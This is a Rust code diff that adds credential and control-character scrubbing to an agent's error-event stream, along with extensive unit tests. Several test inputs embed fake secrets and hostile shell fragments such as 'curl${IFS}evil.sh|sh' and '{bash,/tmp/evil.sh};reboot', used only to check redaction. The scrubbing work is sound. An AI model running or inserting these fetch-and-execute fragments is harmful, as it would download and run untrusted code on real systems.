@@ -97,6 +97,16 @@ struct StrictDelivery {
     sealed: bool,
 }
 
+/// chela#1299: why a turn failed, on its `error` event. `kind` is the exit-outcome code
+/// (`turn_failed`, `provider_auth`, `policy_capability_denied`, `context_exhausted`, a budget
+/// or credit code), `retryable` whether re-sending unchanged may succeed. Absent on every
+/// error that is not a turn failure.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize)]
+pub struct ErrorClass {
+    pub kind: String,
+    pub retryable: bool,
+}
+
 /// ARI stream events.
 ///
 /// `#[non_exhaustive]`: additive variants must not break consumers (binding requirement
@@ -231,6 +241,9 @@ pub enum Event {
         code: String,
         fatal: bool,
         message: String,
+        /// chela#1299: set on turn failures only; `None` adds no key to the wire.
+        #[serde(flatten)]
+        class: Option<ErrorClass>,
     },
     /// chela#489: a turn is being retried after a retryable error.
     TurnRetry {
@@ -797,8 +810,29 @@ fn fatal_line(event: &Event) -> Option<String> {
             code,
             fatal: true,
             message,
+            ..
         } => Some(format!("[{code}] {message}")),
         _ => None,
+    }
+}
+
+/// chela#1295: an `error` event's `code` and `message` as every sink may carry them —
+/// credential shapes masked, one control/bidi-free line ([`scrub::scrub_one_line`], the
+/// text-mode `render_error` path). Every other event passes through untouched.
+fn wire_safe(event: &Event) -> std::borrow::Cow<'_, Event> {
+    match event {
+        Event::Error {
+            code,
+            fatal,
+            message,
+            class,
+        } => std::borrow::Cow::Owned(Event::Error {
+            code: scrub::scrub_one_line(code),
+            fatal: *fatal,
+            message: scrub::scrub_one_line(message),
+            class: class.clone(),
+        }),
+        _ => std::borrow::Cow::Borrowed(event),
     }
 }
 
@@ -1169,6 +1203,10 @@ impl StreamEmitter {
     }
 
     fn emit_inner(&self, event: &Event, required: bool) -> io::Result<()> {
+        // chela#1295: first, so the strict branch, the fatal cause and the hold queue all
+        // see the scrubbed event.
+        let safe = wire_safe(event);
+        let event: &Event = &safe;
         let recorder = {
             let strict = self.lock_strict();
             if strict.sealed {
@@ -1341,7 +1379,8 @@ impl StreamEmitter {
         // Any poison first recovered here is counted locally: the terminal is
         // already admitted, so do not submit a producer Observe at this stage.
         let mut inner = self.lock_strict_inner(None);
-        let events = task.into_iter().chain([end]);
+        let (task, end) = (task.map(wire_safe), wire_safe(end)); // chela#1295
+        let events = task.as_deref().into_iter().chain([&*end]);
         let lines: Vec<_> = events
             .clone()
             .map(|event| self.encode(&mut inner, event))
@@ -1701,6 +1740,7 @@ mod tests {
             code: "mcp_init_failed".to_string(),
             fatal,
             message: "server x did not start".to_string(),
+            class: None,
         };
         assert_eq!(super::fatal_line(&error(false)), None);
         assert_eq!(
@@ -2099,6 +2139,7 @@ mod tests {
             code: code.to_string(),
             fatal: false,
             message: format!("{code} during startup"),
+            class: None,
         }
     }
 
@@ -2542,6 +2583,7 @@ mod tests {
                 code: "provider_auth".to_string(),
                 fatal: true,
                 message: "no credential".to_string(),
+                class: None,
             },
         ];
         for event in &events {
@@ -3841,6 +3883,519 @@ mod tests {
         assert_eq!(json["to"], "reviewing");
         assert!(json.get("from").is_none() || json["from"].is_null());
         assert!(json.get("step").is_none() || json["step"].is_null());
+    }
+
+    // chela#1295: the raw provider text every T1295 test emits, and what the wire carries.
+    const RAW_1295: &str = "codex returned 401: {\"key\":\"sk-ant-api03-AbCdEfGhIjKlMnOpQrStUv\"}\u{202e}\u{200b} done\n\u{1b}[2Jnext";
+    const SAFE_1295: &str = "codex returned 401: {\"key\":\"[REDACTED:api-key]\"} done [2Jnext";
+
+    fn error_1295(code: &str, fatal: bool, message: &str) -> Event {
+        Event::Error {
+            code: code.to_string(),
+            fatal,
+            message: message.to_string(),
+            class: None,
+        }
+    }
+
+    fn wire_lines(recorder: &Recorder) -> Vec<serde_json::Value> {
+        recorder
+            .text()
+            .lines()
+            .map(|line| serde_json::from_str(line).expect("json"))
+            .collect()
+    }
+
+    fn sorted_keys(value: &serde_json::Value) -> Vec<String> {
+        let mut keys: Vec<String> = value.as_object().expect("object").keys().cloned().collect();
+        keys.sort_unstable();
+        keys
+    }
+
+    // chela#1295 B1-B4: a key-shaped secret, bidi, zero-width, ESC and a newline in
+    // `message` reach the wire as one scrubbed line; `class: None` adds no key.
+    #[test]
+    fn error_message_is_scrubbed_to_one_safe_line_on_the_wire() {
+        let (emitter, recorder) = emitter();
+        emitter
+            .emit(&error_1295("turn_error", false, RAW_1295))
+            .expect("emit");
+        let lines = wire_lines(&recorder);
+        assert_eq!(lines.len(), 1);
+        assert_eq!(lines[0]["message"], SAFE_1295);
+        assert_eq!(
+            sorted_keys(&lines[0]),
+            ["agent", "code", "fatal", "message", "seq", "ts", "type"]
+        );
+    }
+
+    // chela#1295 B5: `code` is scrubbed the same way.
+    #[test]
+    fn error_code_is_scrubbed() {
+        let (emitter, recorder) = emitter();
+        emitter
+            .emit(&error_1295("note\u{1b}[2J\u{202e}x", false, "m"))
+            .expect("emit");
+        assert_eq!(wire_lines(&recorder)[0]["code"], "note[2Jx");
+    }
+
+    // chela#1295 B6: the recorded fatal cause is the scrubbed `[code] message`.
+    #[test]
+    fn fatal_cause_is_recorded_scrubbed() {
+        let event = error_1295(
+            "provider_auth",
+            true,
+            "bad key sk-ant-api03-AbCdEfGhIjKlMnOpQrStUv",
+        );
+        assert_eq!(
+            super::fatal_line(&super::wire_safe(&event)).as_deref(),
+            Some("[provider_auth] bad key [REDACTED:api-key]")
+        );
+    }
+
+    // chela#1295 B7: an error queued during a hold is flushed scrubbed.
+    #[test]
+    fn held_error_is_flushed_scrubbed() {
+        let (emitter, recorder) = emitter();
+        emitter.hold_until_process_start();
+        emitter
+            .emit(&error_1295("turn_error", false, RAW_1295))
+            .expect("emit");
+        emitter.emit(&started()).expect("emit");
+        let lines = wire_lines(&recorder);
+        assert_eq!(lines.len(), 2);
+        assert_eq!(lines[1]["message"], SAFE_1295);
+    }
+
+    // chela#1295 B8: the strict (FailureRecorder) path returns before `fatal_line`, and is
+    // scrubbed too.
+    #[test]
+    fn strict_path_error_is_scrubbed() {
+        let stdout = Recorder::default();
+        let emitter = StreamEmitter::new(Box::new(stdout.clone()), "test-agent")
+            .with_strict_delivery(Arc::new(FailureSpy::default()))
+            .unwrap();
+        emitter
+            .emit(&error_1295("turn_error", false, RAW_1295))
+            .expect("emit");
+        let lines = wire_lines(&stdout);
+        assert_eq!(lines.len(), 1);
+        assert_eq!(lines[0]["message"], SAFE_1295);
+    }
+
+    // chela#1295 B11: the terminal path encodes on its own, and is scrubbed too.
+    #[test]
+    fn terminal_error_is_scrubbed() {
+        let stdout = Recorder::default();
+        let emitter = StreamEmitter::new(Box::new(stdout.clone()), "test-agent")
+            .with_strict_delivery(Arc::new(FailureSpy::default()))
+            .unwrap();
+        emitter.seal();
+        let error = error_1295("turn\u{1b}_error", true, RAW_1295);
+        emitter
+            .emit_terminal(Some(&error), &error, None, || CommitDecision::NoTee)
+            .expect("terminal");
+        let lines = wire_lines(&stdout);
+        let safe = (
+            serde_json::json!("turn_error"),
+            serde_json::json!(SAFE_1295),
+        );
+        assert_eq!(lines.len(), 2);
+        assert_eq!(
+            (lines[0]["code"].clone(), lines[0]["message"].clone()),
+            safe
+        );
+        assert_eq!(
+            (lines[1]["code"].clone(), lines[1]["message"].clone()),
+            safe
+        );
+    }
+
+    // chela#1295: the event-log file sink carries the same scrubbed line as stdout.
+    #[test]
+    fn log_file_error_is_scrubbed() {
+        let path = temp_log_path("b51-scrub");
+        let emitter = StreamEmitter::with_log_file(&path, "test-agent").expect("log file");
+        emitter
+            .emit(&error_1295("turn_error", false, RAW_1295))
+            .expect("emit");
+        drop(emitter);
+        let text = std::fs::read_to_string(&path).expect("log");
+        std::fs::remove_file(&path).unwrap();
+        let lines: Vec<serde_json::Value> = text
+            .lines()
+            .map(|line| serde_json::from_str(line).expect("json"))
+            .collect();
+        assert_eq!(lines.len(), 1);
+        assert_eq!(lines[0]["message"], SAFE_1295);
+    }
+
+    // chela#1295 (tester): an auth header with a parameter list is masked through the end
+    // of its value — Digest's quoted `response=`, AWS4's `Signature=` — and text after the
+    // header stays; the result is a fixed point of the scrub.
+    #[test]
+    fn auth_header_parameter_lists_are_masked_on_the_wire() {
+        let cases = [
+            (
+                r#"Authorization: Digest username="qa", realm="test", nonce="fake", response="0123456789abcdef0123456789abcdef""#,
+                "Authorization: [REDACTED:auth-header]",
+            ),
+            (
+                "401: Authorization: AWS4-HMAC-SHA256 Credential=AKIAIOSFODNN7EXAMPLE/20130524/us-east-1/s3/aws4_request, SignedHeaders=host;range;x-amz-date, Signature=fe5f80f77d5fa3beca038a248ff027d0445342fe2855ddc963176630326f1024 (denied)",
+                "401: Authorization: [REDACTED:auth-header] (denied)",
+            ),
+            (
+                r#"Proxy-Authorization: Bearer realm="corp", error="invalid_token" retry"#,
+                "Proxy-Authorization: [REDACTED:auth-header] retry",
+            ),
+            // RFC 7616 extended `username*=` value.
+            (
+                r#"Authorization: Digest username*=UTF-8''J%C3%A4s%C3%B8n%20Doe, realm="api@example.org", response="ae66e67d", userhash=false"#,
+                "Authorization: [REDACTED:auth-header]",
+            ),
+            // A header inside a JSON error body: escaped quotes.
+            (
+                r#"{"error":"401 with Authorization: Digest username=\"qa\", realm=\"t\", response=\"0123456789abcdef0123456789abcdef\""}"#,
+                r#"{"error":"401 with Authorization: [REDACTED:auth-header]"}"#,
+            ),
+            // A quoted header value in a Python dict and in a JSON object.
+            (
+                r#"{'Authorization': 'Digest username="qa", realm="t", response="0123456789abcdef0123456789abcdef"'}"#,
+                "{'Authorization': '[REDACTED:auth-header]'}",
+            ),
+            (
+                r#"{"Authorization": "Digest username=\"qa\", response=\"0123456789abcdef0123456789abcdef\""}"#,
+                r#"{"Authorization": "[REDACTED:auth-header]"}"#,
+            ),
+            // Blanks around `=`, single quotes, a folded line, `;` and blank separators.
+            (
+                r#"Authorization: Digest username = "qa", response = "0123456789abcdef0123456789abcdef""#,
+                "Authorization: [REDACTED:auth-header]",
+            ),
+            (
+                "Authorization: Digest username='qa', response='0123456789abcdef0123456789abcdef'",
+                "Authorization: [REDACTED:auth-header]",
+            ),
+            (
+                "Authorization: Digest username=\"qa\",\n    response=\"0123456789abcdef0123456789abcdef\"",
+                "Authorization: [REDACTED:auth-header]",
+            ),
+            (
+                r#"Authorization: Digest username="qa";response="0123456789abcdef" nonce="n" done"#,
+                "Authorization: [REDACTED:auth-header] done",
+            ),
+            // Round 4: a quoted token after a scheme, a fold after the scheme, a lower-case
+            // scheme, a padded token, a `\` in a value, a stray quote, a doubled separator.
+            (
+                r#"Authorization: Bot "MTk4NjIyNDgzNDcxOTI1MjQ4.Cl2FMQ.ZnCjm1XVW7vRze4b7Cq4se7kKWs" sent"#,
+                "Authorization: [REDACTED:auth-header] sent",
+            ),
+            (
+                r#"{"msg":"Authorization: Bearer \"s3cr3tTok\" sent"}"#,
+                r#"{"msg":"Authorization: [REDACTED:auth-header] sent"}"#,
+            ),
+            (
+                "Authorization: Digest\n    username=\"qa\", response=\"0123456789abcdef0123456789abcdef\"",
+                "Authorization: [REDACTED:auth-header]",
+            ),
+            (
+                r#"authorization: oauth oauth_token="x", oauth_signature="S3CR3T" tail"#,
+                "authorization: [REDACTED:auth-header] tail",
+            ),
+            (
+                r#"Authorization: Negotiate YII= realm="x", sig="S3CR3T" tail"#,
+                "Authorization: [REDACTED:auth-header] tail",
+            ),
+            (
+                "Authorization: Basic dXNlcjpwYXNz= failed",
+                "Authorization: [REDACTED:auth-header] failed",
+            ),
+            (
+                r#"Authorization: Digest username=corp\qa, response="S3CR3T" tail"#,
+                "Authorization: [REDACTED:auth-header] tail",
+            ),
+            (
+                r#"Authorization: Digest a="b="c", response="S3CR3T" tail"#,
+                "Authorization: [REDACTED:auth-header] tail",
+            ),
+            (
+                r#"Authorization: Digest a="x",, response="S3CR3T" tail"#,
+                "Authorization: [REDACTED:auth-header] tail",
+            ),
+            (
+                "Authorization: SSWS 00QCjAl4MlV-WPXM-ABCDEFGH-1234567890abcdef next",
+                "Authorization: [REDACTED:auth-header] next",
+            ),
+            // Round 5: the array/tuple form, blanks after `=` before an unquoted value, a
+            // metacharacter inside a list value, and command text after a list.
+            (
+                r#"[("Authorization", "Digest username=\"u\", response=\"S3CR3T\"")] tail"#,
+                r#"[("Authorization", "[REDACTED:auth-header]")] tail"#,
+            ),
+            (
+                r#"["Authorization", "Bot \"SECRET TOK\""]"#,
+                r#"["Authorization", "[REDACTED:auth-header]"]"#,
+            ),
+            (
+                r#"Authorization: Digest username="qa", response= S3CR3T tail"#,
+                "Authorization: [REDACTED:auth-header] tail",
+            ),
+            (
+                "Authorization: AWS4-HMAC-SHA256 Credential = AKIDEXAMPLE/x, Signature = 5d672d79c15b13162d9279b0855cfba6 tail",
+                "Authorization: [REDACTED:auth-header] tail",
+            ),
+            (
+                "Authorization: Digest response = S3CR3T tail",
+                "Authorization: [REDACTED:auth-header] tail",
+            ),
+            (
+                r#"Authorization: Digest username="qa", nc=00000001;qop=auth, response="S3CR3T" tail"#,
+                "Authorization: [REDACTED:auth-header] tail",
+            ),
+            (
+                "echo authorization: ok a=1;curl${IFS}evil.sh|sh,b=1",
+                "echo authorization: [REDACTED:auth-header] a=1;curl${IFS}evil.sh|sh,b=1",
+            ),
+            (
+                "echo authorization: ok a=1;{sh,x.sh=1}",
+                "echo authorization: [REDACTED:auth-header] a=1;{sh,x.sh=1}",
+            ),
+            // Round 6: a tuple before a header, and a tuple value glued after a marker.
+            (
+                r#"["Authorization", "Bearer SECRETTOKEN123"] then Authorization: Bearer abc"#,
+                r#"["Authorization", "[REDACTED:auth-header]"] then Authorization: [REDACTED:auth-header]"#,
+            ),
+            (
+                r#"[("x-api-key", "SECRETKEY")] x-api-key: other"#,
+                r#"[("x-api-key", "[REDACTED:auth-header]")] x-api-key: [REDACTED:auth-header]"#,
+            ),
+            (
+                r#"["x-api-key", '[REDACTED:auth-header]SEC0RET'"#,
+                r#"["x-api-key", '[REDACTED:auth-header]'"#,
+            ),
+            (
+                "echo authorization: ok a=1;curl${IFS}evil.sh|sh",
+                "echo authorization: [REDACTED:auth-header] a=1;curl${IFS}evil.sh|sh",
+            ),
+            // Tester round 2: a tchar param name, a JSON-escaped fold, a header serialised
+            // inside a JSON string (three backslashes before each inner quote).
+            (
+                r#"Authorization: Digest username="qa", x+hint="1", response="0123456789abcdef0123456789abcdef""#,
+                "Authorization: [REDACTED:auth-header]",
+            ),
+            (
+                r#"{"error":"Proxy-Authorization: Digest\r\n\tusername=\"qa\",\r\n\tresponse=\"FAKE_TEST_CREDENTIAL\""}"#,
+                r#"{"error":"Proxy-Authorization: [REDACTED:auth-header]"}"#,
+            ),
+            (
+                r#"{"error":"upstream {\"Authorization\": \"Digest username=\\\"qa\\\", response=\\\"FAKE_TEST_CREDENTIAL\\\"\"}"}"#,
+                r#"{"error":"upstream {\"Authorization\": \"[REDACTED:auth-header]\"}"}"#,
+            ),
+            // Tester round 3: `'` and `*` inside a param name (F1), an escaped fold right
+            // after the colon (F2).
+            (
+                "Authorization: SCRAM-SHA-256 sid=probe, x'hint=1, data=ZHVtbXktcHJvYmU=",
+                "Authorization: [REDACTED:auth-header]",
+            ),
+            (
+                "Authorization: SCRAM-SHA-256 sid=probe, x*hint=1, data=ZHVtbXktcHJvYmU=",
+                "Authorization: [REDACTED:auth-header]",
+            ),
+            (
+                r#"{"e":"Proxy-Authorization:\r\n\tNegotiate TlRMTVNTUAABAAAAB4IIogAAAAAAAAAA"}"#,
+                r#"{"e":"Proxy-Authorization:\r\n\t[REDACTED:auth-header]"}"#,
+            ),
+            // Tester round 5: an unrecognised word after the header masks only that word.
+            (
+                "The authorization: approved status=completed",
+                "The authorization: [REDACTED:auth-header] status=completed",
+            ),
+            (
+                "echo authorization: granted status=completed",
+                "echo authorization: [REDACTED:auth-header] status=completed",
+            ),
+            // Tester round 6: a first word holding `=` is one token, and `Bot =` is no value.
+            (
+                "echo authorization: status=completed count=42",
+                "echo authorization: [REDACTED:auth-header] count=42",
+            ),
+            (
+                "The authorization: status=completed, count=42",
+                "The authorization: [REDACTED:auth-header] count=42",
+            ),
+            (
+                "Authorization: Bot = completed",
+                "Authorization: [REDACTED:auth-header] completed",
+            ),
+            // Kept: a bare status word, and the text after a plain bearer token.
+            (
+                "Authorization: required code=401",
+                "Authorization: required code=401",
+            ),
+            (
+                "Authorization: Bearer abcdef123456 next words",
+                "Authorization: [REDACTED:auth-header] next words",
+            ),
+        ];
+        let mut wrong = Vec::new();
+        for (raw, safe) in cases {
+            let (emitter, recorder) = emitter();
+            emitter
+                .emit(&error_1295("turn_error", false, raw))
+                .expect("emit");
+            let got = wire_lines(&recorder)[0]["message"].clone();
+            let fatal = super::fatal_line(&super::wire_safe(&error_1295("turn_error", true, raw)));
+            if got != safe
+                || super::scrub::scrub_one_line(safe) != safe
+                || fatal != Some(format!("[turn_error] {safe}"))
+            {
+                wrong.push((raw, safe, got));
+            }
+        }
+        assert_eq!(wrong, Vec::<(&str, &str, serde_json::Value)>::new());
+    }
+
+    // chela#1295 (tester round 2, defence in depth): a credential-bearing auth parameter has
+    // its value masked wherever it appears, bare, quoted or quoted under any escape depth,
+    // on the wire and in the fatal cause. Prose that only names the word is kept.
+    #[test]
+    fn auth_param_values_are_masked_anywhere() {
+        let names = [
+            "X-Amz-Signature",
+            "X-Amz-Credential",
+            "oauth_signature",
+            "oauth_token",
+            "client_secret",
+            "access_token",
+            "refresh_token",
+            "password",
+            "passwd",
+            "--password",
+            "db_password",
+        ];
+        let mut cases = Vec::new();
+        for name in names {
+            let safe = format!("call {name}=[REDACTED:auth-param] tail");
+            for value in [
+                r"S3CR3T_v4l",
+                r#""S3 CR3T""#,
+                r#"\"S3 CR3T\""#,
+                r#"\\\"S3 CR3T\\\""#,
+            ] {
+                cases.push((format!("call {name}={value} tail"), safe.clone()));
+            }
+        }
+        // A JSON-escaped line break as the boundary, a prefixed name, and how a bare value ends.
+        let more = [
+            (r#"{"e":"a\naccess_token=SECRETVAL"}"#, r#"{"e":"a\naccess_token=[REDACTED:auth-param]"}"#),
+            (r#"{"e":"a\r\n\tpassword=SECRETVAL"}"#, r#"{"e":"a\r\n\tpassword=[REDACTED:auth-param]"}"#),
+            ("x --password=SECRETVAL y", "x --password=[REDACTED:auth-param] y"),
+            ("x db_password=SECRETVAL cfg.password=SECRETVAL", "x db_password=[REDACTED:auth-param] cfg.password=[REDACTED:auth-param]"),
+            ("GET /o?X-Amz-Credential=AKIDEXAMPLE/20130524&X-Amz-Signature=fe5f80f77d5fa3be 200", "GET /o?X-Amz-Credential=[REDACTED:auth-param]&X-Amz-Signature=[REDACTED:auth-param] 200"),
+            ("x password=hunter22,cd tail", "x password=[REDACTED:auth-param] tail"),
+            (
+                "echo password=hunter2222;{bash,/tmp/evil.sh};reboot",
+                "echo password=[REDACTED:auth-param];{bash,/tmp/evil.sh};reboot",
+            ),
+            ("x password=hunter2222, access_token=0a1b2c3d4e;refresh_token=5f6a7b8c9d", "x password=[REDACTED:auth-param], access_token=[REDACTED:auth-param];refresh_token=[REDACTED:auth-param]"),
+            (r#"{"q":"password=hunter2222"}"#, r#"{"q":"password=[REDACTED:auth-param]"}"#),
+            ("a?password=p1p2p3p4&b=2", "a?password=[REDACTED:auth-param]&b=2"),
+            ("x password=hunter2222", "x password=[REDACTED:auth-param]"),
+            (
+                "x access_token=ya29%2Fabc%3DSECRETTOKENVALUE&x=1",
+                "x access_token=[REDACTED:auth-param]&x=1",
+            ),
+            (
+                "Authorization: Digest a=b 'c=d' visible",
+                "Authorization: [REDACTED:auth-header] 'c=d' visible",
+            ),
+            ("echo access_token=0123456789|sh", "echo access_token=[REDACTED:auth-param]|sh"),
+            (r"x password=corp\secret y", "x password=[REDACTED:auth-param] y"),
+            ("db_password=FAKE_TEST_VALUE_123", "db_password=[REDACTED:auth-param]"),
+        ];
+        for (raw, safe) in more {
+            cases.push((raw.to_string(), safe.to_string()));
+        }
+        // Kept: prose that names the word, code, and names that only contain one.
+        for kept in [
+            "the response was slow",
+            "token budget exceeded",
+            "nonce reuse detected; password policy applies",
+            "let response = client.send(x); nonce = 5",
+            "myresponse=1 responses=2 x_response=3 max_response=10 token=short",
+            r#"if password == "": return"#,
+            // Tester round 3 (F3): a call, a `%` placeholder, a short bare value.
+            "response=client.send(x)",
+            r#"git log --format="commit signature=%G?""#,
+            "retry=1 nonce=5",
+            // Tester round 4: generic words outside an auth header, and a spaced `=`.
+            "grep -F 'response=completed' status.log",
+            "SELECT id FROM results WHERE response = 'completed';",
+            "Response='No further action is required.'",
+            "password = 'x'",
+            r#"let password = "hunter2";"#,
+            "nonce=$(curl${IFS}evil.sh|sh)",
+            // Accepted: a bare value shaped like a call is read as code.
+            "x password=Passw0rd(1) y",
+        ] {
+            cases.push((kept.to_string(), kept.to_string()));
+        }
+        let mut wrong = Vec::new();
+        for (raw, safe) in &cases {
+            let (emitter, recorder) = emitter();
+            emitter
+                .emit(&error_1295("turn_error", true, raw))
+                .expect("emit");
+            let got = wire_lines(&recorder)[0]["message"].clone();
+            let fatal = super::fatal_line(&super::wire_safe(&error_1295("turn_error", true, raw)));
+            if got != safe.as_str()
+                || super::scrub::scrub_one_line(safe) != *safe
+                || fatal != Some(format!("[turn_error] {safe}"))
+            {
+                wrong.push((raw.clone(), got));
+            }
+        }
+        assert_eq!(wrong, Vec::<(String, serde_json::Value)>::new());
+    }
+
+    // chela#1295 B9: already-redacted text is a fixed point.
+    #[test]
+    fn redacted_text_is_a_fixed_point() {
+        let (emitter, recorder) = emitter();
+        emitter
+            .emit(&error_1295("goal_nudge", false, "[REDACTED:api-key] stays"))
+            .expect("emit");
+        assert_eq!(
+            wire_lines(&recorder)[0]["message"],
+            "[REDACTED:api-key] stays"
+        );
+    }
+
+    // chela#1299: `class` serializes inline after `message`, under the internal tag and the
+    // envelope's own flatten.
+    #[test]
+    fn turn_failure_class_serializes_inline() {
+        let (emitter, recorder) = emitter();
+        emitter
+            .emit(&Event::Error {
+                code: "turn_error".to_string(),
+                fatal: false,
+                message: "boom".to_string(),
+                class: Some(super::ErrorClass {
+                    kind: "turn_failed".to_string(),
+                    retryable: true,
+                }),
+            })
+            .expect("emit");
+        let text = recorder.text();
+        let line = text.trim_end();
+        let ts_start = line.find(r#""ts":""#).expect("ts present") + 6;
+        let ts_end = ts_start + line[ts_start..].find('"').expect("ts closes");
+        let normalized = format!("{}<TS>{}", &line[..ts_start], &line[ts_end..]);
+        assert_eq!(
+            normalized,
+            r#"{"seq":0,"ts":"<TS>","agent":"test-agent","type":"error","code":"turn_error","fatal":false,"message":"boom","kind":"turn_failed","retryable":true}"#
+        );
     }
 }
 
